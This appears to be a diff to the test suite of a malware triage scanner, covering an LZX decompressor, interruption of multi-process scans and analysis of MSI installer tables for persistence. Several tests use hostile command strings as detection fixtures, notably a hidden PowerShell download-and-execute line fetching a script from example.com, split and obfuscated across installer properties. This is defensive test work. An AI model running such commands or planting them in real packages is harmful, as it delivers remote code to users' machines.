@@ -12901,7 +12901,7 @@ class _LzxWriter:
         self.words = bytearray()
         self.acc = 0
         self.count = 0
-        self.intel_done = False
+        self.intel_done = self.lengths_done = False
 
     def bits(self, value, n):
         self.acc = (self.acc << n) | (value & ((1 << n) - 1))
@@ -12914,15 +12914,18 @@ class _LzxWriter:
     def _lengths(self, n, length):
         for _ in range(20):
             self.bits(5, 4)
+        # Each is the difference from the block before, and these never change.
         for _ in range(n):
-            self.bits((0 - length) % 17, 5)
+            self.bits(0 if self.lengths_done else (0 - length) % 17, 5)
 
     def header(self):
         if not self.intel_done:
             self.bits(0, 1)
             self.intel_done = True
 
-    def block(self, tokens, aligned=False):
+    def block(self, tokens, aligned=False, frames=0):
+        """`frames` is how much there is once it is written, for one that goes
+        over the end of a frame, where the bits begin on a word again."""
         self.header()
         size = sum(1 if isinstance(t, int) else t[0] for t in tokens)
         self.bits(2 if aligned else 1, 3)
@@ -12934,7 +12937,12 @@ class _LzxWriter:
         self._lengths(256, 9)
         self._lengths(self.MAIN - 256, 9)
         self._lengths(249, 8)
+        self.lengths_done = True
+        done = first = frames - size
         for token in tokens:
+            if frames and done > first and done % 32768 == 0:
+                self.bits(0, -self.count % 16)
+            done += 1 if isinstance(token, int) else token[0]
             if isinstance(token, int):
                 self.bits(token, 9)
                 continue
@@ -12951,6 +12959,8 @@ class _LzxWriter:
                 self.bits(*self.ALIGNED_CODES[footer & 7])
             else:
                 self.bits(footer, extra)
+        if frames and frames % 32768 == 0:
+            self.bits(0, -self.count % 16)
 
     def stored(self, data):
         self.header()
@@ -12992,6 +13002,102 @@ def test_matches_decode_in_verbatim_and_aligned_blocks(aligned):
     assert problems == [] and out == bytes(expected)
 
 
+@pytest.mark.parametrize("seed", range(8))
+def test_every_kind_of_block_and_match_decodes_across_frames(seed):
+    """Blocks of all three kinds, matches at every distance and the three used
+    last again, over more than one frame, against what they stand for."""
+    rng, writer, expected, last = random.Random(seed), _LzxWriter(), bytearray(), [1, 1, 1]
+    for number in range(9):
+        if number % 4 == 3:
+            data = rng.randbytes(rng.choice([1, 2, 777, 9000]))
+            data = data[:32768 - len(expected) % 32768]
+            writer.stored(data)
+            expected += data
+            last = [1, 1, 1]
+            continue
+        tokens = []
+        for _ in range(1500):
+            room = 32768 - len(expected) % 32768        # no match goes over the end of a frame
+            slot = rng.choice([None, None, 0, 1, 2, 3, 3])
+            length = rng.choice([2, 5, 8, 9, 10, 40, 257])
+            if slot is None or not expected or length > room or (slot < 3 and last[slot] > len(expected)):
+                tokens.append(rng.randrange(256))
+                expected.append(tokens[-1])
+                continue
+            footer = 0
+            if slot == 3:
+                offset = min(rng.choice([1, 2, 3, 6, 14, 100, 5000, 65000]), len(expected))
+                slot, footer = _lzx_match(offset)
+                last = [offset, *last[:2]]
+            else:
+                offset = last[slot]
+                last[0], last[slot] = offset, last[0]
+            tokens.append((length, slot, footer))
+            for _ in range(length):
+                expected.append(expected[-offset])
+        # The end of each frame starts on a word, so blocks here end with one.
+        while len(expected) % 32768 and number % 2:
+            tokens.append(7)
+            expected.append(7)
+        writer.block(tokens, aligned=number % 4 == 1, frames=len(expected))
+    out, problems = lzx_module.decompress(writer.done(), len(expected), 16, 0, 1 << 24)
+    assert not problems and out == bytes(expected)
+
+
+def test_a_match_reaches_no_further_than_the_window_or_the_start():
+    for offset, before, good in ((32765, 40000, True), (30, 30, True), (31, 30, False)):
+        writer = _LzxWriter()
+        writer.MAIN = 256 + 30 * 8          # a window of 32 KiB
+        writer.block([1] * before + [(5, *_lzx_match(offset))], frames=before + 5)
+        out, problems = lzx_module.decompress(writer.done(), before + 5, 15, 0, 1 << 20)
+        assert (not problems) == good and len(out) == (before + 5 if good else before // 32768 * 32768)
+    # Only an uncompressed block can leave a distance of nothing, or a longer one.
+    for size, distance, good in ((2, 1, True), (2, 0, False), (2, 3, False), (40000, 32768, True), (40000, 32769, False)):
+        writer = _LzxWriter()
+        writer.MAIN = 256 + 30 * 8
+        body = random.Random(size).randbytes(size)
+        writer.stored(body)
+        at = writer.words.index(struct.pack("<III", 1, 1, 1))
+        writer.words[at:at + 4] = struct.pack("<I", distance)
+        writer.block([(5, 0, 0)])
+        out, problems = lzx_module.decompress(writer.done(), size + 5, 15, 0, 1 << 20)
+        assert (not problems) == good
+        if good:
+            for _ in range(5):
+                body += body[-distance:][:1]
+            assert out == body
+
+
+def test_the_distances_used_last_are_forgotten_where_the_stream_starts_again():
+    writer = _LzxWriter()
+    writer.block([1, 2, 3, 4, 5, (5, *_lzx_match(5))] + [6] * 32758, frames=32768)
+    writer.intel_done = writer.lengths_done = False
+    writer.block([7, 8, 9, (3, 0, 0)])
+    out, problems = lzx_module.decompress(writer.done(), 32774, 16, 1, 1 << 20)
+    assert not problems and out[32768:] == bytes([7, 8, 9, 9, 9, 9])
+
+
+def test_a_call_inside_the_target_of_another_is_not_one():
+    frame = bytes(100) + b"\xe8\xe8\x00\x00\x00\xe8\x10\x00\x00\x00" + bytes(100) + b"\xe8" * 9
+    out = lzx_module._e8(frame, 0, 1 << 20)
+    first, second = 0xE8 - 100, 0x10 - 105
+    assert out == bytes(100) + b"\xe8" + struct.pack("<i", first) + b"\xe8" + struct.pack("<i", second) + frame[110:]
+
+
+def test_codes_that_cannot_be_are_refused():
+    with pytest.raises(lzx_module.LzxError, match="over-subscribed"):
+        lzx_module._tree([1, 1, 1], "main")
+    table, width = lzx_module._tree([2, 0, 1], "main")
+    assert width == 2 and table == [2 << 5 | 1, 2 << 5 | 1, 2, lzx_module._NONE]
+    with pytest.raises(lzx_module.LzxError, match="matched no symbol"):
+        lzx_module._Bits(b"\xff\xff").symbol((table, width))
+    bits = lzx_module._Bits(bytes(6))
+    with pytest.raises(lzx_module.LzxError, match="ended early"):
+        for _ in range(100):
+            bits.read(16)
+    assert bits.used() == bits.end or bits.used() == bits.end + 16
+
+
 def test_a_stored_block_after_a_compressed_one_starting_on_a_word_boundary():
     """The format reads one to sixteen bits of padding before stored data,
     never none: when the header ends exactly on a word, a whole word is
@@ -13018,6 +13124,17 @@ def test_a_stream_that_ends_early_says_so():
     stream = _stored([b"x" * 1000])[:200]
     out, problems = lzx_module.decompress(stream, 1000, 16, 0, 1 << 20)
     assert problems and len(out) < 1000
+    for end in range(40):
+        out, problems = lzx_module.decompress(stream[:end], 1000, 16, 0, 1 << 20)
+        assert problems and not out
+    # Every end there can be to a compressed one, where zeros go on as bytes.
+    writer = _LzxWriter()
+    writer.block([1] * 40000 + [(9, 0, 0)] * 100, frames=40900)
+    whole = writer.done()
+    for end in (*range(1200, 1300), *range(len(whole) - 300, len(whole))):
+        out, problems = lzx_module.decompress(whole[:end], 40900, 16, 0, 1 << 20)
+        assert len(out) in (0, 32768, 40900) and out[:40000] == b"\1" * len(out[:40000])
+        assert problems or out == b"\1" * 40900
 
 
 def test_every_truncation_and_mutation_of_a_help_file_is_read_without_raising():
@@ -18041,6 +18158,62 @@ def test_a_scan_that_is_asked_to_end_leaves_nothing(tmp_path, jobs):
     assert not left()
 
 
+#: Starts a scan, waits until it has a folder to unpack in, which is when its
+#: processes are asked for, or says that there can be only one, and presses
+#: Ctrl+C for everything in the same window.
+_PRESSES = """
+import os, signal, subprocess, sys, time
+if os.name == "nt":
+    import ctypes
+    ctypes.windll.kernel32.SetConsoleCtrlHandler(None, False)
+# What is started in the background is started with the key switched off.
+signal.signal(signal.SIGINT, signal.default_int_handler)
+folder, temp, said = sys.argv[1:]
+with open(said, "wb") as out:
+    scan = subprocess.Popen([sys.executable, "-m", "maltriage", "scan", folder, "-q", "-v", "--jobs", "2"],
+                            stdin=subprocess.DEVNULL, stdout=out, stderr=out)
+    until = time.monotonic() + 60
+    while scan.poll() is None and not (os.listdir(temp) or os.path.getsize(said)) and time.monotonic() < until:
+        time.sleep(0.05)
+    time.sleep(1)
+    early = scan.poll() is not None
+    signal.signal(signal.SIGINT, signal.SIG_IGN)
+    os.kill(0, signal.CTRL_C_EVENT if os.name == "nt" else signal.SIGINT)
+    try:
+        code = scan.wait(60)
+    except subprocess.TimeoutExpired:
+        scan.kill()
+        code = 99
+sys.exit(98 if early else code)
+"""
+
+
+def test_ctrl_c_from_the_keyboard_ends_a_scan_with_several_processes(tmp_path):
+    """The real key, in a window of its own that is not shown. Whether this
+    works on Windows was not known until v0.7.51: every other test of it calls
+    what the key would."""
+    folder, temp, said = tmp_path / "in", tmp_path / "temp", tmp_path / "said.txt"
+    folder.mkdir()
+    temp.mkdir()
+    text = "".join(f"a line that is not like another, http://example.com/{n}\n" for n in range(100_000))
+    for name in range(8):
+        (folder / f"{name}.txt").write_text(text, encoding="utf-8")
+    if os.name == "nt":
+        hidden = subprocess.STARTUPINFO()
+        hidden.dwFlags |= subprocess.STARTF_USESHOWWINDOW
+        alone = {"creationflags": subprocess.CREATE_NEW_CONSOLE, "startupinfo": hidden}
+    else:
+        alone = {"start_new_session": True}
+    env = dict(os.environ, TEMP=str(temp), TMP=str(temp), TMPDIR=str(temp),
+               PYTHONPATH=str(Path(cli.__file__).parents[1]))
+    done = subprocess.run([sys.executable, "-c", _PRESSES, str(folder), str(temp), str(said)],
+                          env=env, timeout=180, **alone)
+    words = said.read_text(encoding="utf-8", errors="replace")
+    assert done.returncode == cli.EXIT_UNFINISHED, words
+    assert "stopped before it was finished" in words and "Traceback" not in words
+    assert not list(temp.iterdir())
+
+
 def test_ctrl_c_ends_a_scan_with_a_word_and_not_a_traceback(tmp_path, monkeypatch, capsys):
     def stopped(*args, **kwargs):
         raise KeyboardInterrupt
@@ -18129,7 +18302,20 @@ _TABLE_COLUMNS = {      # name: type, as an MSI writes it
                        ("Description", 0x1FFF)],
     "Shortcut": [("Shortcut", 0x2D48), ("Directory_", 0xD48), ("Name", 0xF80), ("Component_", 0xD48), ("Target", 0xD48),
                  ("Arguments", 0x1DFF), ("Description", 0x1FFF), ("Hotkey", 0x1502), ("Icon_", 0x1D48),
-                 ("IconIndex", 0x1502), ("ShowCmd", 0x1502), ("WkDir", 0x1D48)]}
+                 ("IconIndex", 0x1502), ("ShowCmd", 0x1502), ("WkDir", 0x1D48)],
+    "Property": [("Property", 0x2D48), ("Value", 0xF00)],
+    "Directory": [("Directory", 0x2D48), ("Directory_Parent", 0x1D48), ("DefaultDir", 0xFFF)],
+    "Component": [("Component", 0x2D48), ("ComponentId", 0x1D26), ("Directory_", 0xD48), ("Attributes", 0x502),
+                  ("Condition", 0x1DFF), ("KeyPath", 0x1D48)],
+    "File": [("File", 0x2D48), ("Component_", 0xD48), ("FileName", 0xFFF), ("FileSize", 0x104), ("Version", 0x1D48),
+             ("Language", 0x1D14), ("Attributes", 0x1502), ("Sequence", 0x502)],
+    "MoveFile": [("FileKey", 0x2D48), ("Component_", 0xD48), ("SourceName", 0x1FFF), ("DestName", 0x1FFF),
+                 ("SourceFolder", 0x1D48), ("DestFolder", 0xD48), ("Options", 0x502)],
+    "CustomAction": [("Action", 0x2D48), ("Type", 0x502), ("Source", 0x1D48), ("Target", 0x1DFF)],
+    "MsiServiceConfigFailureActions": [
+        ("MsiServiceConfigFailureActions", 0x2D48), ("Name", 0xDFF), ("Event", 0x502), ("ResetPeriod", 0x1104),
+        ("RebootMessage", 0x1FFF), ("Command", 0x1FFF), ("Actions", 0x1D00), ("DelayActions", 0x1D00),
+        ("Component_", 0xD48)]}
 
 
 def _msi_tables(rows, wide_numbers=False, shuffled=False):
@@ -18232,6 +18418,100 @@ def test_an_ordinary_service_is_low_and_a_hidden_command_at_sign_in_is_held(writ
     held = analyse(write("b.msi", _starting_msi({"Registry": [
         {"Root": 1, "Key": _RUN_KEY, "Name": "a", "Value": "powershell -w hidden -enc " + _ENCODED}]})))
     assert held.severity == "medium"
+
+
+# v0.7.51: text of a package, put together as Windows Installer does.
+
+_GIVEN = [("A", "power"), ("B", "shell -w hid"), ("N", "A"), ("BRACKETS", "[A]{x}"), ("TWICE", "[A]")]
+
+
+@pytest.mark.parametrize("text, made", [
+    ("[A][B]den", "powershell -w hidden"), ("p[\\o]w[\\ershell]r", "power"), ("[\\[]A[\\]] [\\{]b[\\}]", "[A] {b}"),
+    ("a[NOTHING]b", "ab"), ("[[N]]", "power"), ("[[N]x]", ""), ("[%TEMP]\\a.exe", "%TEMP%\\a.exe"), ("a[~]b", "a b"),
+    ("[INSTALLDIR]a [SystemFolder]b", "[INSTALLDIR]a [SystemFolder]b"), ("[#file1] [!f] [$c] [1]", "[#file1] [!f] [$c] [1]"),
+    ("{as it is}", "{as it is}"), ("{[%A]}{b}", "%A%{b}"), ("[{A}]", "[{A}]"), ("{x[A]}", "xpower"), ("a{x[NOTHING][A]}b", "ab"), ("[BRACKETS]", "[A]{x}"),
+    ("[a", "[a"), ("a]", "a]"), ("[]", "[]"), ("[A", "[A"), ("", "")])
+def test_a_text_of_a_package_is_put_together(text, made):
+    tables = _msi_tables({"Property": [{"Property": k, "Value": v} for k, v in _GIVEN],
+                          "Directory": [{"Directory": "INSTALLDIR", "DefaultDir": "a"}],
+                          "CustomAction": [{"Type": 51, "Source": "Later", "Target": "x"}]})
+    tables["Property"] += b"x"      # which Windows does not mind
+    assert msi_module._formatted(tables)(text) == [made]
+
+
+def test_a_property_that_is_set_later_can_have_either_value():
+    rows = {"Property": [{"Property": "A", "Value": "one"}, {"Property": "RAW", "Value": "[A]"}],
+            "Directory": [{"Directory": "D", "DefaultDir": "a"}],
+            "CustomAction": [{"Type": 51, "Source": "A", "Target": "two"}, {"Type": 51, "Source": "B", "Target": "<[A]>"}]}
+    formatted = msi_module._formatted(_msi_tables(rows))
+    assert formatted("[A]") == ["one", "two"] and formatted("[B]") == ["<one>", "<two>"]
+    assert formatted("[RAW]") == ["[A]"]
+    # Said once, whichever value it has.
+    key = {"Root": 2, "Key": _RUN_KEY, "Name": "a", "Value": "[A].exe"}
+    taken = {"Root": 2, "Key": _TAKEN[0][0], "Name": "Debugger", "Value": "[A].exe"}
+    assert msi_module.starts(_msi_tables({**rows, "Registry": [key, taken]})) == (
+        {"program at sign-in": 1}, {"starts another program in place of one": 1}, ["one.exe", "two.exe"] * 2)
+    # With no table of folders a name may be one of them, so it is kept.
+    del rows["Directory"]
+    assert msi_module._formatted(_msi_tables(rows))("[X][A]") == ["[X]one", "[X]two"]
+
+
+def test_text_that_grows_without_end_does_not():
+    doubling = [{"Type": 51, "Source": f"P{n}", "Target": f"[P{n + 1}]" * 60} for n in range(20)]
+    doubling += [{"Type": 51, "Source": "P20", "Target": "x" * 60}, {"Type": 51, "Source": "ME", "Target": "a[ME]"}]
+    rows = {"CustomAction": doubling + [{"Type": 50, "Source": "P0", "Target": "-x"}] * 50,
+            "Directory": [{"Directory": "D", "DefaultDir": "a"}]}
+    started = time.monotonic()
+    found = dict(msi_module.actions(_msi_tables(rows)))["commands.txt"]
+    assert time.monotonic() - started < 20 and len(found) < 1 << 24
+    # Neither one that is long nor many that are.
+    wide = {"Property": [{"Property": "L", "Value": "y" * 60_000}],
+            "Directory": [{"Directory": "D", "DefaultDir": "a"}],
+            "CustomAction": [{"Type": 51, "Source": f"Q{n}", "Target": "[L]" * 50 + str(n)} for n in range(300)]}
+    found = dict(msi_module.actions(_msi_tables(wide)))["commands.txt"].splitlines()
+    assert len(found[0]) == 60_001 and sum(map(len, found)) < 8 << 20
+    assert msi_module._formatted(_msi_tables(rows))("[ME]") == ["a"]
+
+
+_DOWNLOADS = "powershell.exe -nop -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://example.com/a.ps1')"
+
+
+@pytest.mark.parametrize("given", ["[A][B]", _DOWNLOADS.replace("e", "[\\e]"), _DOWNLOADS.replace("o", "o[NOTHING]")])
+def test_a_command_in_pieces_is_read_wherever_a_package_has_it(write, given):
+    given_to = {"Property": [{"Property": "A", "Value": _DOWNLOADS[:30]}, {"Property": "B", "Value": _DOWNLOADS[30:]}],
+                "Directory": [{"Directory": "D", "DefaultDir": "a"}]}
+    for table, row in (("CustomAction", {"Type": 0xC00 + 34, "Source": "D", "Target": given}),
+                       ("ServiceInstall", {"Name": "a", "ServiceType": 16, "StartType": 2, "Arguments": given}),
+                       ("MsiServiceConfigFailureActions", {"Name": "a", "Command": given}),
+                       ("Shortcut", {"Directory_": "DesktopFolder", "Target": "[SystemFolder]cmd.exe", "Arguments": given}),
+                       ("Registry", {"Root": 2, "Key": "Software\\Microsoft\\Windows\\CurrentVersion\\R[\\u]n",
+                                     "Name": "a", "Value": given})):
+        report = analyse(write("a.msi", _starting_msi({**given_to, table: [row]})))
+        held = [f["key"] for child in report.children for f in child.findings if f["severity"] == "medium"]
+        assert "script_dropper" in held, table
+
+
+def test_drivers_and_commands_for_when_a_service_fails_are_counted():
+    later, _, lines = msi_module.starts(_msi_tables({
+        "ServiceInstall": [{"Name": "a", "ServiceType": 1, "StartType": 0}, {"Name": "b", "ServiceType": 16, "StartType": 2},
+                           {"Name": "c", "ServiceType": 1, "StartType": 3}],
+        "MsiServiceConfigFailureActions": [{"Name": "b", "Command": "again.exe"}, {"Name": "b"}]}))
+    assert later == {"driver": 1, "service": 1, "command for when a service fails": 1} and lines == ["again.exe"]
+
+
+def test_a_file_put_in_the_startup_folder_is_counted():
+    folders = [("StartupFolder", "TARGETDIR", "."), ("TARGETDIR", "", "SourceDir"), ("ProgramMenuFolder", "TARGETDIR", "."),
+               ("S1", "ProgramMenuFolder", "STARTU~1|Startup:x"), ("S2", "S1", "."), ("S3", "P", "Startup"),
+               ("P", "M", "Programs"), ("M", "TARGETDIR", "Start Menu"), ("N1", "ProgramMenuFolder", "Startup tools"),
+               ("N2", "TARGETDIR", "Startup"), ("N3", "S1", "deeper"), ("N4", "N5", "."), ("N5", "S1", "Startup"), ("L1", "L2", "."), ("L2", "L1", ".")]
+    rows = {"Directory": [{"Directory": d, "Directory_Parent": p, "DefaultDir": n} for d, p, n in folders],
+            "Component": [{"Component": f"c{d}", "Directory_": d} for d, _, _ in folders] + [
+                {"Component": "gone", "Directory_": "nowhere"}],
+            "File": [{"File": f"f{d}", "Component_": f"c{d}", "FileName": "a.exe"} for d, _, _ in folders]
+            + [{"File": "x", "Component_": "StartupFolder"}]}
+    assert msi_module.starts(_msi_tables(rows))[0] == {"file in the startup folder": 4}
+    rows = {"MoveFile": [{"FileKey": "a", "DestFolder": "StartupFolder"}, {"FileKey": "b", "DestFolder": "INSTALLDIR"}]}
+    assert msi_module.starts(_msi_tables(rows))[0] == {"file in the startup folder": 1}
 
 
 def test_a_table_that_is_not_as_it_is_described_is_said_to_be(write):
